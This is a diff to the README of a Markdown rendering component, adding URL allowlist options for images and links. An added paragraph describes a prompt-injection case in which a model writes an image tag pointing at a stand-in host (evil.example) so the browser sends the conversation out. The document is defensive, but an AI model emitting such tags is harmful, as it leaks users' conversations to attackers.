@@ -6,6 +6,8 @@ It is built for streaming. Pass the text as an accessor and it follows the text 
 
 The text is never read as HTML. Every piece of it is escaped, and HTML written in the Markdown is shown as text. A link keeps its URL only for `http:`, `https:`, `mailto:` and relative URLs; an image only for `http:`, `https:` and relative URLs. Any other URL, such as `javascript:` or `data:`, leaves the text alone, with no link. No `style` attribute is set, so it works under a strict Content-Security-Policy.
 
+An image loads as soon as it is shown, with no click, and the text is often a model's answer: after a prompt injection, a model can write `![](https://evil.example/?q=<the conversation>)` and the browser sends it. By default any `http:` or `https:` image and link is kept, as in Streamdown. When the text is not trusted, name the hosts it may use with `allowedImagePrefixes` and `allowedLinkPrefixes` (a refused image shows its alt text, a refused link its text), or set a CSP `img-src` for the page. Images are always loaded with `referrerpolicy="no-referrer"`, so the image host does not learn the page's URL.
+
 shadcn's Markdown wraps Vercel's Streamdown. nebula takes no dependency, so the parser is its own; the look is Streamdown's.
 
 ```sh
@@ -122,6 +124,9 @@ Markdown({ children: 'Footnotes are marked with **', parseIncompleteMarkdown: fa
 | `newTabLabel` | `string` | `' (opens in a new tab)'` | Read by screen readers after the text of an external link. |
 | `copyLabel` | `string` | `'Copy'` | The copy button's name. |
 | `copiedLabel` | `string` | `'Copied'` | Its name once copied, also announced. |
+| `allowedImagePrefixes` | `readonly string[]` | `['*']` | The URL prefixes an image may come from, such as `'https://cdn.example.com/'`, or `'/'` for the site's relative URLs. Matched on the resolved URL: same origin, then whole path segments. `'*'` allows any. |
+| `allowedLinkPrefixes` | `readonly string[]` | `['*']` | The same, for links. `mailto:` links are not concerned. |
+| `defaultOrigin` | `string` | — | What relative URLs and prefixes are resolved against. |
 | `class` | `Reactive<string>` | — | Merged last. |
 | `id` | `string` | — | The root's `id`. |
 
